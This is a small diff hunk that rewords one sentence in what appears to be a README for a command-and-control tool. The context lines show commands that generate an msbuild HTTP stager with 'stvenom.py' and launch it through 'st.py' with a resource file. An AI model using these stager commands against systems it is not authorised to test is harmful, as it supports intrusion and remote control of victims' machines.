@@ -28,7 +28,7 @@ $ python ./stvenom.py msbuild http 8089 --ip $(ip -4 addr show wlp2s0 | grep -oP
 [*] Launch with 'python3.7 st.py -r msbuild.res'
 ```
 
-Launch the stager using the resource file generated:
+Launch the stager using the generated resource file:
 ```
 $ python3.7 st.py -r msbuild.res
 
